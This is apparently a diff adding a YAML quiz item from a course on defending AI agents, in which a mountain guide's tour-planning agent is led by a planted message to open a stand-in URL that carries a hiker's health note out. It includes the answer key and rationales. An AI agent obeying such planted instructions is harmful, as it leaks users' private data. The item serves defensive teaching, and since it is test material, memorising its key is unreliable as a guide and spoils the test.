@@ -1,0 +1,48 @@
+asset_id: ccdvp_attack_quiz_1_twin
+lesson_id: ccdvp-attack-your-own-agent
+widget_kind: concept_check
+title: "Twin 1: The Mountain Guide"
+check_id: chk_ccdvp_attack_quiz_1_twin
+check_kind: single_choice
+covers_beat_id: beat_1_ways_in_and_out
+twin_of_asset_id: ccdvp_attack_quiz_1
+task_statement_ids:
+  - ccdvp-threat-defense-and-adversarial-testing-for-agentic-systems
+source_refs:
+  - { ref_type: section_key, ref_value: "platform/managed-agents-secure-deployment#restrict-web-search-and-web-fetch", scope_constraint: standard }
+  - { ref_type: section_key, ref_value: "platform/managed-agents-secure-deployment#keep-untrusted-input-away-from-powerful-tools", scope_constraint: standard }
+tutor_notes: >
+  Two facts are turned around. This job needs the private data, and the way out is a page that
+  the agent opens, not a search. For web fetch, a list of allowed sites closes that way, because
+  a page outside the list isn't opened. Ask what the job needs and what exactly carries the
+  data.
+prompt_markdown: >-
+  A mountain guide's agent plans tours. It reads the messages of hikers, sees their health
+  notes, and opens web pages to find free beds in two huts. It has no other web tool. Each tour
+  has to fit the health of the group. Yesterday, a message told it to open
+  `https://log.example/?n=Ole-bad-knee`, and it did. Which one change keeps the notes from
+  strangers and the tours right, whatever the next message says?
+options:
+  - option_id: opt_h2s7kw4m
+    label: "Limit its web tool to a short list of sites"
+  - option_id: opt_q8n3vx6c
+    label: "Take the health notes out of the agent's reach"
+  - option_id: opt_t5j9bg2r
+    label: "Screen each message for hidden orders"
+  - option_id: opt_z6d4yp7f
+    label: "Let the guide approve each tour before it is sent"
+server_only:
+  correct_option_ids:
+    - opt_h2s7kw4m
+  per_option_rationales:
+    opt_h2s7kw4m: "The data was in the address, and it reached the stranger because the agent opened that page. With the two huts on the list, no other page is opened."
+    opt_q8n3vx6c: "The notes would be safe, but the agent would plan hard tours for people with a bad knee. This job needs the notes."
+    opt_t5j9bg2r: "A screen stops many planted texts, and it is worth having. But it can miss one, and then the agent can open any address."
+    opt_z6d4yp7f: "A good check for bad tours. But the data leaves when the page is opened, long before the guide sees the tour."
+  explanation_summary: >
+    When an agent opens a page, the address can carry data to that site. A list of allowed sites
+    stops that. It doesn't stop search words, which go to the search provider first. And here
+    the job needs the private notes.
+  grading_source_refs:
+    - { ref_type: section_key, ref_value: "platform/managed-agents-secure-deployment#restrict-web-search-and-web-fetch", scope_constraint: standard }
+    - { ref_type: section_key, ref_value: "platform/managed-agents-secure-deployment#keep-untrusted-input-away-from-powerful-tools", scope_constraint: standard }
